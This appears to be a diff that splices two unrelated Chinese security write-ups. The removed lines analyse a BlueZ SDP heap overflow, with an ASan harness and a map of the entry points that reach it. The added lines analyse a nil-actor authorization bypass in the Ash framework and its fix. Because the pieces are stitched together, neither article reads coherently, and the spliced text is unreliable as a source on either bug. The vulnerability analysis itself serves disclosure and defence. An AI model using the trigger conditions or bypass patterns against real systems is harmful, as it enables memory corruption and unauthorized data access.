-<li>本地 D-Bus  <code>ProfileManager1.RegisterProfile</code>  确实任何本地用户都能调（ <code>bluetooth.conf</code>  的 default context 就写着  <code>allow send_destination=&quot;org.bluez&quot;</code> ，handler 里没有 uid 检查），但  <code>adapter_service_add()</code>  要求  <code>rec-&gt;svclass</code>  有效，而  <code>svclass</code>  只有 0x0001 是 <strong>sequence</strong> 时才会被赋值（ <code>extract_svclass_uuid()</code>  只认  <code>SDP_IS_SEQ</code> ）。既然必带 seq，就自带余量，不会溢出。</li>
-<li>能造出触发形态的只有两条入口：bluetoothd 带  <code>-C/--compat</code>  时的  <code>/var/run/sdp</code> （0660 root:bluetooth）→  <code>SDP_SVC_REGISTER_REQ</code>  →  <code>service_register_req()</code>  →  <code>extract_pdu_server()</code>  直接从 PDU 建记录，<strong>没有 svclass 检查</strong>；或者  <code>--experimental</code>  下  <code>GetServiceRecords</code>  对  <code>device-&gt;tmp_records</code>  全量序列化（那张表不过 svclass 检查）。</li>
-<li>默认配置（不带  <code>-C</code> 、不带  <code>--experimental</code> ）下，远程能走到序列化器，但库里不会存在能触发它的记录，<strong>远端单独完不成攻击</strong>。CVSS 把攻击向量记为 L 与此一致，没必要往「远程 RCE」上解读。</li>
+<li>authorize_if：false 表示没通过，继续看下一条；</li>
+<li>forbid_if：false 表示不禁止，继续看下一条；</li>
+<li>authorize_unless：false 表示条件不成立，整条 policy 直接授权；</li>
+<li>forbid_unless：false 表示禁止。</li>
 </ul>
-<h2 id="二-两趟序列化2-字节丢在哪"><a class="anchor" href="#二-两趟序列化2-字节丢在哪">#</a> 二、两趟序列化：2 字节丢在哪</h2>
-<p><code>sdp_gen_record_pdu()</code>  本身很短（ <code>lib/bluetooth/sdp.c:914</code> ）：先  <code>sdp_list_foreach(rec-&gt;attrlist, sdp_attr_size, buf)</code>  数总长度， <code>bt_malloc0(buf-&gt;buf_size)</code>  分配，再  <code>sdp_list_foreach(rec-&gt;attrlist, sdp_attr_pdu, buf)</code>  逐个属性写。</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">int</span> <span class="title">sdp_gen_record_pdu</span><span class="params">(<span class="keyword">const</span> <span class="keyword">sdp_record_t</span> *rec, <span class="keyword">sdp_buf_t</span> *buf)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">	<span class="built_in">memset</span>(buf, <span class="number">0</span>, <span class="keyword">sizeof</span>(<span class="keyword">sdp_buf_t</span>));</span><br><span class="line">	sdp_list_foreach(rec-&gt;attrlist, sdp_attr_size, buf);  <span class="comment">/* 第 1 趟：只数字节 */</span></span><br><span class="line"></span><br><span class="line">	buf-&gt;data = bt_malloc0(buf-&gt;buf_size);                 <span class="comment">/* 按数出来的尺寸分配 */</span></span><br><span class="line">	<span class="keyword">if</span> (!buf-&gt;data)</span><br><span class="line">		<span class="keyword">return</span> -ENOMEM;</span><br><span class="line">	buf-&gt;data_size = <span class="number">0</span>;</span><br><span class="line"></span><br><span class="line">	sdp_list_foreach(rec-&gt;attrlist, sdp_attr_pdu, buf);   <span class="comment">/* 第 2 趟：真写 */</span></span><br><span class="line">	<span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>第 1 趟的  <code>sdp_attr_size</code>  就是  <code>sdp_gen_buffer()</code> （764 行）。它给每个属性加「3 字节属性 ID + 类型长度 + 数据长度」，而<strong>外层 sequence 头的那 2 个字节</strong>，只在下面这个条件里留：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">static</span> <span class="keyword">int</span> <span class="title">sdp_gen_buffer</span><span class="params">(<span class="keyword">sdp_buf_t</span> *buf, <span class="keyword">sdp_data_t</span> *d)</span></span></span><br><span class="line"><span class="function"></span>&#123;</span><br><span class="line">	<span class="keyword">int</span> orig = buf-&gt;buf_size;</span><br><span class="line"></span><br><span class="line">	<span class="keyword">if</span> (buf-&gt;buf_size == <span class="number">0</span> &amp;&amp; d-&gt;dtd == <span class="number">0</span>) &#123;   <span class="comment">/* 外层 sequence 头：2 字节 */</span></span><br><span class="line">		buf-&gt;buf_size += <span class="keyword">sizeof</span>(<span class="keyword">uint8_t</span>);</span><br><span class="line">		buf-&gt;buf_size += <span class="keyword">sizeof</span>(<span class="keyword">uint8_t</span>);</span><br><span class="line">	&#125;</span><br><span class="line">	buf-&gt;buf_size += <span class="keyword">sizeof</span>(<span class="keyword">uint8_t</span>) + <span class="keyword">sizeof</span>(<span class="keyword">uint16_t</span>);  <span class="comment">/* 属性 ID：3 */</span></span><br><span class="line">	buf-&gt;buf_size += sdp_get_data_type_size(d-&gt;dtd);</span><br><span class="line">	buf-&gt;buf_size += sdp_get_data_size(buf, d);</span><br><span class="line">	...</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p><code>d-&gt;dtd == 0</code>  是什么？ <code>sdp.h</code>  里  <code>SDP_DATA_NIL</code>  的值就是  <code>0x00</code> ， <code>SDP_UINT32</code>  是  <code>0x0a</code> ， <code>SDP_TEXT_STR8</code>  是  <code>0x25</code> ， <code>SDP_SEQ8</code>  是  <code>0x35</code> 。一条正常记录的第一个属性 dtd 永远不会是 0，所以这个「给外层头留 2 字节」的分支是一次都没执行过的死代码。记录属性的顺序由  <code>sdp_attr_add()</code>  按 attrId 排序（ <code>sdp_list_insert_sorted</code>  +  <code>sdp_attrid_comp_func</code> ），所以「第一个属性」就是 attrId 最小的那个。</p>
-<p>写趟在  <code>sdp_append_to_buf()</code> （2844 行）。它在补头<strong>之前</strong>先做了容量检查：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (dst-&gt;data_size + len &gt; dst-&gt;buf_size) &#123;   <span class="comment">/* 2853：先查容量 */</span></span><br><span class="line">	SDPERR(<span class="string">&quot;Cannot append&quot;</span>);</span><br><span class="line">	<span class="keyword">return</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (dst-&gt;data_size == <span class="number">0</span> &amp;&amp; dtd == <span class="number">0</span>) &#123;         <span class="comment">/* 2858：再补 2 字节头 */</span></span><br><span class="line">	*p = SDP_SEQ8;</span><br><span class="line">	dst-&gt;data_size += <span class="keyword">sizeof</span>(<span class="keyword">uint8_t</span>);</span><br><span class="line">	dst-&gt;data_size += <span class="keyword">sizeof</span>(<span class="keyword">uint8_t</span>);</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="built_in">memcpy</span>(dst-&gt;data + dst-&gt;data_size, data, len); <span class="comment">/* 2866：起点已经被抬到 +2 */</span></span><br><span class="line">dst-&gt;data_size += len;</span><br></pre></td></tr></table></figure>
-<p><code>sdp_append_to_pdu()</code>  对每个属性单独准备一小块  <code>append</code> （ <code>sdp_set_attrid</code>  写 3 字节 ID、 <code>sdp_gen_pdu</code>  写值），再整块  <code>sdp_append_to_buf()</code>  进记录缓冲区。第一条属性进来时  <code>dst-&gt;data_size == 0</code> ， <code>dst-&gt;data</code>  是  <code>bt_malloc0</code>  出来的全零， <code>dtd = *p</code>  自然也是 0，于是 2858 行的条件成立。问题是容量检查在 2853 行已经放行了： <code>0 + 8 &gt; 8</code>  不成立，放行后才  <code>data_size += 2</code> ，接着  <code>memcpy</code>  从 +2 开始写 8 个字节，落在  <code>[2..9]</code> ，而缓冲区总共只有 8 个字节。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798234040169-5z2ti-bf1_flow.png?v=3" alt="两趟序列化的尺寸差：sizing 趟没算 2 字节外层 sequence 头，写趟在容量检查之后才补" /></p>
-<p>这里还有个容易看漏的细节： <code>sdp_gen_buffer()</code>  的 782 行和  <code>sdp_append_to_buf()</code>  的 2870 行都有 SEQ8→SEQ16 的提升逻辑，但两边判断的不是同一个值。写趟看的是  <code>dst-&gt;data_size &gt; UCHAR_MAX</code> （追加完之后的累计长度），sizing 趟看的是  <code>buf-&gt;buf_size &gt; UCHAR_MAX &amp;&amp; d-&gt;dtd == SDP_SEQ8</code> ，只给本身就是顶层 SEQ8 的属性加 1 字节，完全没算外层记录头变长。所以前面说的提升多出 1 字节，sizing 趟也同样没留位置。</p>
-<h2 id="三-asan-实测两种越界落点"><a class="anchor" href="#三-asan-实测两种越界落点">#</a> 三、ASan 实测：两种越界落点</h2>
-<p>BlueZ 的这个库函数可以脱离 bluetoothd 单独编译：把  <code>lib/bluetooth/sdp.c</code> 、 <code>uuid.c</code> 、 <code>bluetooth.c</code> 、 <code>hci.c</code>  四个文件用  <code>-fsanitize=address -g -O1</code>  编译，写一个小 harness 直接造  <code>sdp_record_t</code> ：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">sdp_record_t</span> *rec = sdp_record_alloc();</span><br><span class="line"><span class="keyword">uint32_t</span> v = <span class="number">0xdeadbeef</span>;</span><br><span class="line">sdp_attr_add(rec, SDP_ATTR_RECORD_HANDLE, sdp_data_alloc(SDP_UINT32, &amp;v));</span><br><span class="line"></span><br><span class="line"><span class="keyword">sdp_buf_t</span> buf;</span><br><span class="line"><span class="built_in">memset</span>(&amp;buf, <span class="number">0</span>, <span class="keyword">sizeof</span>(buf));</span><br><span class="line">sdp_gen_record_pdu(rec, &amp;buf);       <span class="comment">/* 记录只有 1 个属性：0x0000 = 0xdeadbeef */</span></span><br></pre></td></tr></table></figure>
-<p>单属性 uint32 的实测结果：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">==…==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x602000000038 ...</span><br><span class="line">WRITE of size 8 at 0x602000000038 thread T0</span><br><span class="line">    #0 ... __interceptor_memcpy</span><br><span class="line">    #1 ... in sdp_append_to_buf lib/bluetooth/sdp.c:2866</span><br><span class="line">    #2 ... in sdp_append_to_pdu lib/bluetooth/sdp.c:2904</span><br><span class="line">    #3 ... in sdp_attr_pdu lib/bluetooth/sdp.c:906</span><br><span class="line">    #4 ... in sdp_list_foreach lib/bluetooth/sdp_lib.h:56</span><br><span class="line">    #5 ... in sdp_gen_record_pdu lib/bluetooth/sdp.c:924</span><br><span class="line">...</span><br><span class="line">0x602000000038 is located 0 bytes to the right of 8-byte region [0x602000000030,0x602000000038)</span><br></pre></td></tr></table></figure>
-<p><code>sdp_gen_record_pdu()</code>  之前的 sizing 只数出 8 字节（ <code>3 + 1 + 4</code> ）， <code>bt_malloc0(8)</code>  拿到 8 字节堆块， <code>memcpy</code>  从 +2 开始写 8 字节，越界 2 字节正好落在 0x…038。关掉  <code>halt_on_error</code>  看不带 ASan 的内存转储会更直观：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">offset:  0   1   2   3   4   5   6   7 |  8   9</span><br><span class="line">bytes:  35  08  09  00  00  0a  de  ad | be  ef</span><br><span class="line">        SEQ8 len  attr-id   UINT32  值 0xdeadbeef</span><br></pre></td></tr></table></figure>
-<p><code>35</code>  是外层 SEQ8 头， <code>08</code>  是它记的长度（ <code>data_size - 2 = 8</code> ）， <code>09 00 00</code>  是属性 ID（类型  <code>SDP_UINT16</code>  + id  <code>0x0000</code> ）， <code>0a</code>  是  <code>SDP_UINT32</code> ，接着 4 个字节是值。堆块 [0..7] 装到  <code>ad</code>  就满了，值的后 2 个字节  <code>be ef</code>  被写到了堆块外的 8、9 号位置。所以越界写出的内容就是<strong>属性值的最后 2 个字节</strong>（对 string 来说就是最后 2 个字符），完全由记录内容控制。</p>
-<p>string 的越界分两段。 <code>SDP_TEXT_STR8</code>  的属性长度是  <code>3 + 2 + L</code> （属性 ID 3 字节 + 类型 / 长度 2 字节 + L 字节串）， <code>buf_size = L + 5</code> ；追加后  <code>data_size = 2 + (L + 5) = L + 7</code> 。只要  <code>L + 7 &gt; 255</code>  即  <code>L ≥ 249</code> ， <code>sdp_append_to_buf()</code>  末尾的  <code>if (dst-&gt;data_size &gt; UCHAR_MAX &amp;&amp; dtd == SDP_SEQ8)</code>  就会触发：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (dst-&gt;data_size &gt; UCHAR_MAX &amp;&amp; dtd == SDP_SEQ8) &#123;</span><br><span class="line">	<span class="keyword">short</span> offset = <span class="keyword">sizeof</span>(<span class="keyword">uint8_t</span>) + <span class="keyword">sizeof</span>(<span class="keyword">uint8_t</span>);   <span class="comment">/* 2 */</span></span><br><span class="line">	memmove(dst-&gt;data + offset + <span class="number">1</span>, dst-&gt;data + offset,</span><br><span class="line">			dst-&gt;data_size - offset);</span><br><span class="line">	*p = SDP_SEQ16;</span><br><span class="line">	dst-&gt;data_size += <span class="number">1</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>它把 [2..] 整段后移 1 字节，把  <code>*p</code>  改成  <code>SDP_SEQ16</code> （ <code>0x36</code> ），再  <code>data_size += 1</code> 。于是： <code>memcpy</code>  那一下已经写出 2 字节， <code>memmove</code>  又多推出 1 字节 → 一共 3 字节。</p>
-<p>用 L=250 跑，ASan 在 2866 行的  <code>memcpy</code>  先报一次；把  <code>halt_on_error=0</code>  放它继续跑，2872 行的  <code>memmove</code>  会报第二次：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">==…==ERROR: AddressSanitizer: heap-buffer-overflow ...  (2866 memcpy)</span><br><span class="line">==…==ERROR: AddressSanitizer: heap-buffer-overflow ...</span><br><span class="line">    #1 ... in sdp_append_to_buf lib/bluetooth/sdp.c:2872</span><br><span class="line">    #2 ... in sdp_append_to_pdu lib/bluetooth/sdp.c:2904</span><br></pre></td></tr></table></figure>
-<p>非 ASan 的转储能看到提升后的头： <code>36 00 ff 09 01 00 25 fa 41 41 …</code> ， <code>36</code>  是 SEQ16、 <code>00 ff</code>  是长度 255，尾巴多出来的 3 个字节都是  <code>0x41</code> （串里的  <code>A</code> ）。 <code>data_size</code>  停在 258，缓冲区是 255 ⇒ 3 字节越界。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798234045168-huic0-bf2_landing.png?v=3" alt="越界落点：单属性 uint32 的 8 字节堆块 +2 字节；string L=250 经 SEQ8→SEQ16 提升变 3 字节" /></p>
-<h2 id="为什么带-sequence-的记录不会越界"><a class="anchor" href="#为什么带-sequence-的记录不会越界">#</a> 为什么带 sequence 的记录不会越界</h2>
-<p>把几种记录形态都放进 harness 里跑，结果分成三档。下面这张表里的数都是实测值（ <code>buf_size</code>  是 sizing 趟的产物， <code>data_size</code>  是  <code>sdp_gen_record_pdu()</code>  返回后的  <code>buf-&gt;data_size</code> ）：</p>
-<table>
-<thead>
-<tr>
-<th>记录形态</th>
-<th>buf_size</th>
-<th>追加后 data_size</th>
-<th>外层头</th>
-<th>越界</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td>单属性 uint32（0x0000 = 0xdeadbeef）</td>
-<td>8</td>
-<td>10</td>
-<td>SEQ8</td>
-<td>+2</td>
-</tr>
-<tr>
-<td>单属性 STR8，L=243</td>
-<td>248</td>
-<td>250</td>
-<td>SEQ8</td>
-<td>+2</td>
-</tr>
-<tr>
-<td>单属性 STR8，L=248</td>
-<td>253</td>
-<td>255</td>
-<td>SEQ8</td>
-<td>+2</td>
-</tr>
-<tr>
-<td>单属性 STR8，L=249</td>
-<td>254</td>
-<td>257</td>
-<td>SEQ16</td>
-<td>+3</td>
-</tr>
-<tr>
-<td>单属性 STR8，L=250</td>
-<td>255</td>
-<td>258</td>
-<td>SEQ16</td>
-<td>+3</td>
-</tr>
-<tr>
-<td>2 个 scalar 属性（uint32 + uint16）</td>
-<td>14</td>
-<td>10</td>
-<td>-</td>
-<td>0</td>
-</tr>
-<tr>
-<td>0x0000 uint32 + 0x0001 SEQ8(uuid16)</td>
-<td>25</td>
-<td>18</td>
-<td>-</td>
-<td>0</td>
-</tr>
-</tbody>
-</table>
-<p>表里最后两行的原因不一样，分开来看。</p>
-<p><strong>2 个纯 scalar 属性：不越界，但会静默丢属性。</strong> 第一条属性追加完， <code>data_size</code>  就是  <code>2 + 8 = 10</code> ；第二条是 uint16（3 + 1 + 2 = 6）， <code>10 + 6 = 16 &gt; 14</code> ，2853 行的检查直接  <code>SDPERR(&quot;Cannot append&quot;)</code>  返回。记录就这样少了一个属性，没有任何报错返回给调用者， <code>sdp_gen_record_pdu()</code>  照样返回 0。这是这个函数里另一个独立的毛病（不算安全漏洞，但确实是 bug）。同样的逻辑放到单属性记录上，第一条刚好  <code>0 + len == buf_size</code>  过检，才撞上那 2 字节的越界。</p>
-<p><strong>带 sequence 属性：有 7 字节余量兜着。</strong> 这是 sizing 趟的另一个怪处： <code>get_data_size()</code> （673 行）在 pass 1（ <code>buf-&gt;data == NULL</code> ）时对每个子项调  <code>sdp_gen_buffer(buf, child)</code> ，这个调用会把子项尺寸加进  <code>buf-&gt;buf_size</code>  并返回一个新增量，而  <code>get_data_size()</code>  把这些增量累加当返回值， <code>sdp_gen_buffer()</code>  又把它  <code>+=</code>  了一次。seq 属性里的子项尺寸相当于被算了两遍，每个子项至少多算 4 字节。 <code>0x0001 SEQ8(uuid16)</code>  的记录里，这 7 字节余量正好消化了 2 字节缺口， <code>data_size=18 &lt; buf_size=25</code> ，不会越界。</p>
-<p>这也解释了两个现象：第一，为什么要把「第一个属性是 scalar/string」当作触发条件，因为只要先出现一个 seq 属性，多算出来的字节就把缺口盖住了；第二，为什么 D-Bus 注册入口触发不了，因为它要求记录里必须带一个 0x0001 的 seq 属性（见下一节）。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798234049648-nxlba-bf3_matrix.png?v=3" alt="边界矩阵：越界 / 静默丢属性 / slack 兜住三档，以及 SEQ8→SEQ16 的提升阈值" /></p>
-<h2 id="五-谁能把畸形记录送进来"><a class="anchor" href="#五-谁能把畸形记录送进来">#</a> 五、谁能把畸形记录送进来</h2>
-<p>把  <code>sdp_gen_record_pdu()</code>  的调用点全仓翻一遍，只有 3 个：</p>
+<p>于是 forbid_if expr (owner_id != ^actor (:id)) 后面跟 authorize_if always () 的写法，在 nil actor 下变成「不禁止」加「always 授权」；authorize_unless 更直接，false 就是授权。</p>
+<p>同一个表达式换成 actor: %{id: nil} 不会触发，因为它不是 nil，会走正常的 filter 求值，结果是 403。这个洞只对「完全没有 actor」的请求成立。</p>
+<p><img data-src="/uploads/2026/12/1798404068580-3r52c-ash133554_fig1_chain.png?v=2" alt="nil actor 下检查链的走向" /></p>
+<h2 id="换几种写法也漏自定义检查-嵌套分组和字段策略"><a class="anchor" href="#换几种写法也漏自定义检查-嵌套分组和字段策略">#</a> 换几种写法也漏：自定义检查、嵌套分组和字段策略</h2>
+<p>边界用例在另一个只依赖 ash 的 Mix 项目里跑，资源和 policy 与上面相同，只改 mix.exs 里的版本号。3.42.1 上下面几种写法都能复现。</p>
+<p>自定义 FilterCheck：</p>
+<figure class="highlight elixir"><table><tr><td class="code"><pre><span class="line"><span class="class"><span class="keyword">defmodule</span> <span class="title">Ash7.Checks.NotOwner</span></span> <span class="keyword">do</span></span><br><span class="line">  <span class="keyword">use</span> Ash.Policy.FilterCheck</span><br><span class="line"></span><br><span class="line">  <span class="variable">@impl</span> <span class="keyword">true</span></span><br><span class="line">  <span class="function"><span class="keyword">def</span> <span class="title">filter</span></span>(_actor, _context, _opts) <span class="keyword">do</span></span><br><span class="line">    expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"><span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">policy action(<span class="symbol">:update_custom</span>) <span class="keyword">do</span></span><br><span class="line">  forbid_if Ash7.Checks.NotOwner</span><br><span class="line">  authorize_if always()</span><br><span class="line"><span class="keyword">end</span></span><br></pre></td></tr></table></figure>
+<p>policy_group 里再套一层 policy_group，内层 policy 用同样的 forbid_if，nil actor 一样能改记录。</p>
+<p>字段策略（field policy）用 authorize_unless 时也会漏：</p>
+<figure class="highlight elixir"><table><tr><td class="code"><pre><span class="line">field_policies <span class="keyword">do</span></span><br><span class="line">  field_policy <span class="symbol">:secret</span> <span class="keyword">do</span></span><br><span class="line">    authorize_unless expr(owner_id != ^actor(<span class="symbol">:id</span>))</span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"></span><br><span class="line">  field_policy <span class="symbol">:*</span> <span class="keyword">do</span></span><br><span class="line">    authorize_if always()</span><br><span class="line">  <span class="keyword">end</span></span><br><span class="line"><span class="keyword">end</span></span><br></pre></td></tr></table></figure>
+<p>3.42.1 下匿名读回来的 secret 是明文 &quot;TOP-SECRET-field&quot;，3.43.0 下变成 % Ash.ForbiddenField {}。advisory 的「受影响配置」只点了 action 上的 policy，没有提字段策略；字段策略这条是实测发现的，它用的还是同一个 FilterCheck，行为和 action policy 一样。</p>
+<p>反过来，这几种写法在 3.42.1 上就没有漏：forbid_unless expr (owner_id == ^actor (:id)) 后面补 authorize_if always ()（nil actor 被拒、owner 通过），正向的 authorize_if expr (owner_id == ^actor (:id))，以及不引用 ^actor 的静态 FilterCheck。</p>
+<p>一个容易踩的小坑：advisory 建议把 forbid_if expr (owner_id != ^actor (:id)) 改写成 forbid_unless expr (owner_id == ^actor (:id))，但只写这一条的话 owner 自己也会 403，因为没有任何 authorize_* 检查让它通过。原来那句 authorize_if always () 得留着。</p>
+<p><img data-src="/uploads/2026/12/1798404264817-iixd1-ash133554_fig3_matrix.png?v=2" alt="边界用例在 3.42.1 与 3.43.0 的对照结果" /></p>
+<h2 id="补丁删掉的-10-行"><a class="anchor" href="#补丁删掉的-10-行">#</a> 补丁删掉的 10 行</h2>
+<p>commit dff8324（2026-12-26，提交信息 &quot;fix: don't decide actor-referencing filter checks up front for a nil actor&quot;）只动了 lib/ash/policy/filter_check.ex，把上面那个 strict_check (nil, ...) 子句整段删掉：</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="deletion">-      def strict_check(nil, authorizer, opts) do</span></span><br><span class="line"><span class="deletion">-        opts = Keyword.put_new(opts, :resource, authorizer.resource)</span></span><br><span class="line"><span class="deletion">-</span></span><br><span class="line"><span class="deletion">-        if Ash.Expr.template_references_actor?(filter(nil, authorizer, opts)) do</span></span><br><span class="line"><span class="deletion">-          &#123;:ok, false&#125;</span></span><br><span class="line"><span class="deletion">-        else</span></span><br><span class="line"><span class="deletion">-          try_strict_check(nil, authorizer, opts)</span></span><br><span class="line"><span class="deletion">-        end</span></span><br><span class="line"><span class="deletion">-      end</span></span><br><span class="line"><span class="deletion">-</span></span><br><span class="line">       def strict_check(actor, authorizer, opts) do</span><br><span class="line">         try_strict_check(actor, authorizer, opts)</span><br><span class="line">       end</span><br></pre></td></tr></table></figure>
+<p>删掉之后，nil actor 和别的 actor 走同一条 try_strict_check/3：filter (nil, ...) 照常调用，^actor (:id) 在 Ash.Expr.fill_template 里填成 nil，表达式变成 owner_id != nil，再交给 try_eval 或者下推成 filter。结果就是 nil actor 和「id 为 nil 的 actor」得到同样的答案。</p>
+<p>同一个 template_references_actor? 判断在 Ash 里还有两处，lib/ash/query/query.ex 的 add_action_filters 和 lib/ash/changeset/changeset.ex 的 filter/2，那两处遇到 nil actor 是直接报 ActionRequiresActor 错误，没有返回 false。给出 {:ok, false} 的只有 FilterCheck 这一处，所以删掉这一个子句就够了。</p>
+<p>commit 另外加了 119 行测试（test/policy/filter_condition_test.exs），用 nil、%{id: nil} 和另一个 actor 三种身份，把读、改、update_unless、删各测一遍；还在 test/support/policy_simple/resources/car.ex 里加了一条 authorize_if expr (^actor (:admin) == true) 的 policy，注释写着这条在无 actor 时会被静态判成 false，用来覆盖过滤成 false 的读路径。</p>
+<p><img data-src="/uploads/2026/12/1798404466537-cp627-ash133554_fig2_diff.png?v=2" alt="修复前后 strict_check 的差别" /></p>
+<h2 id="同日发布的另外五个修复"><a class="anchor" href="#同日发布的另外五个修复">#</a> 同日发布的另外五个修复</h2>
+<p>3.43.0 当天一共带了 6 个安全修复，其余 5 个和 nil actor 没有关系，根因各自独立：</p>
 <ul>
-<li><code>src/sdpd-request.c:609</code>  的  <code>extract_attrs()</code> ，被  <code>service_attr_req()</code> （SDP_SVC_ATTR_REQ 0x0006）和  <code>service_search_attr_req()</code> （0x0007）调用；</li>
-<li><code>src/device.c:3651</code>  的  <code>get_service_records()</code> ，对应 D-Bus  <code>org.bluez.Device1.GetServiceRecords</code> ，方法表里标的是  <code>GDBUS_EXPERIMENTAL_METHOD</code> ；</li>
-<li><code>src/device.c:6011</code>  的  <code>store_sdp_record()</code> ，在远端设备的 SDP 浏览结果落盘  <code>cache/&lt;dev&gt;/sdp</code>  时序列化。</li>
+<li>CVE-2026-147603（GHSA-5hwm-3jc5-p5wq）：keyset 分页在字段策略之前构造游标，<strong>metadata</strong>.keyset 里留着被隐藏字段的真实值，Base64 JSON 可读。</li>
+<li>CVE-2026-154312（GHSA-pcf2-cch2-ff94）：Ash.Type.Struct 只把 public 字段交给 authorizer，private_fields :hide 的资源经 :struct 类型返回时漏掉私有字段的字段策略。</li>
+<li>CVE-2026-140865（GHSA-35qg-5ggg-xq97）：批量或原子操作返回的记录里，没有被默认 select 的私有属性跳过了字段策略。</li>
+<li>CVE-2026-155842（GHSA-pjjf-9wr5-2qg4）：Ash.update_many/4 的原子路径没有把返回行重新 load，return_records?: true 时字段策略保护的字段明文返回。</li>
+<li>CVE-2026-147785（GHSA-6g69-v6gw-9j92）：Ash.Filter.parse_input/2 只检查谓词命名的属性，at_path 把路径包进 get_path 时没有校验嵌入资源里的私有属性。</li>
 </ul>
-<p><strong>远端 SDP 查询：能进序列化器，但只能触发已有记录。</strong> SDP server 的 L2CAP PSM 1 在  <code>src/sdpd-server.c</code>  里直接 bind/listen，没有设 security level；内核  <code>net/bluetooth/l2cap_core.c</code>  对  <code>L2CAP_PSM_SDP</code>  会把  <code>BT_SECURITY_LOW</code>  降成  <code>BT_SECURITY_SDP</code> （无认证、无加密），所以未配对的远端设备也能发 SDP 请求。 <code>service_attr_req()</code>  按 handle  <code>sdp_record_find()</code>  到记录后调  <code>extract_attrs()</code> ，而  <code>extract_attrs()</code>  第一行不管你请求哪个 attribute，都会调用  <code>sdp_gen_record_pdu(rec, &amp;pdu)</code>  把整条记录序列化一遍。另一条  <code>service_search_attr_req()</code>  范围更宽， <code>sdp_get_record_list()</code>  遍历全库，UUID pattern 命中的每条记录都会进  <code>extract_attrs()</code> 。不过远端只能触发库里已有的记录， <code>SDP_SVC_REGISTER_REQ</code> / <code>UPDATE</code> / <code>REMOVE</code>  受  <code>process_request()</code>  里的  <code>if (req-&gt;local)</code>  限制，L2CAP 上来的请求  <code>local</code>  永远是 0。</p>
-<p><strong>本地 D-Bus 注册：任意本地用户都能调，但会被 svclass 检查拦住。</strong>  <code>src/bluetooth.conf</code>  的  <code>&lt;policy context=&quot;default&quot;&gt;</code>  写着  <code>allow send_destination=&quot;org.bluez&quot;</code> ， <code>register_profile()</code> （profile.c:2542）里也没有 uid/polkit 检查， <code>options[&quot;ServiceRecord&quot;]</code>  里的 XML 被  <code>sdp_xml_parse_record()</code>  解析后走  <code>adapter_service_add()</code>  →  <code>add_record_to_server()</code>  进  <code>service_db</code> 。但  <code>adapter_service_add()</code> （adapter.c:1433）开头就有一道校验：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">svc_uuid = bt_uuid2string(&amp;rec-&gt;svclass);</span><br><span class="line"><span class="keyword">if</span> (!svc_uuid)</span><br><span class="line">	<span class="keyword">return</span> -ENOMEM;</span><br></pre></td></tr></table></figure>
-<p><code>rec-&gt;svclass</code>  只有在 attr 0x0001 存在、且<strong>是 sequence</strong>（ <code>extract_svclass_uuid()</code>  要求  <code>SDP_IS_SEQ(dtd)</code> ）、且首子项是 UUID 时才会被赋值。实测把 0x0001 设为 scalar 的 UUID16 时  <code>svclass.type == 0</code> ， <code>bt_uuid2string</code>  返回 NULL、记录被拒；改成 SEQ8 (uuid16) 后能注册成功，但因为带了 seq，有 7 字节余量，不会越界。而且注册这一步本身并不调用序列化器， <code>ext_register_record()</code>  只是把记录插进库里，要等后续 SDP 查询才会触发  <code>extract_attrs()</code> 。</p>
-<p><strong>能造出触发形态的入口只剩两个。</strong> 一个是 bluetoothd 带  <code>-C/--compat</code>  时才开的 unix socket  <code>/var/run/sdp</code> （ <code>sdpd-server.c</code>  里  <code>chmod 0660</code> ，root:bluetooth 组可写）。本地进程往里发  <code>SDP_SVC_REGISTER_REQ</code>  →  <code>service_register_req()</code> （sdpd-service.c:803）→  <code>extract_pdu_server()</code>  直接从 PDU 建记录，这条路<strong>没有 svclass 检查</strong>，可以塞一条单属性 scalar/string 记录进  <code>service_db</code> ；之后无论本地还是附近任意设备发一条  <code>SDP_SVC_ATTR_REQ</code> （或者用  <code>SEARCH_ATTR</code>  的 UUID 命中它，因为  <code>service_register_req()</code>  会给缺 browse group 的记录补  <code>PUBLIC_BROWSE_GROUP</code> ），就会在  <code>extract_attrs()</code>  里触发 2 / 3 字节越界。另一个是  <code>--experimental</code>  下的  <code>GetServiceRecords</code> ：它会对  <code>device-&gt;tmp_records</code>  全量调  <code>sdp_gen_record_pdu()</code> ，而  <code>tmp_records</code>  来自远端设备 SDP 响应，同样不过 svclass 检查；附近一台恶意设备在响应里塞条单属性记录，本地用户一调这个方法就会溢出。至于  <code>store_sdp_record()</code>  落盘那条路径， <code>update_bredr_services()</code>  里先判断了  <code>profile_uuid = bt_uuid2string(&amp;rec-&gt;svclass); if (!profile_uuid) continue;</code> ，能落盘的记录必然带 0x0001 seq，不会越界。GATT 数据库那边由  <code>record_new()</code>  创建的记录也都自带 seq 属性。</p>
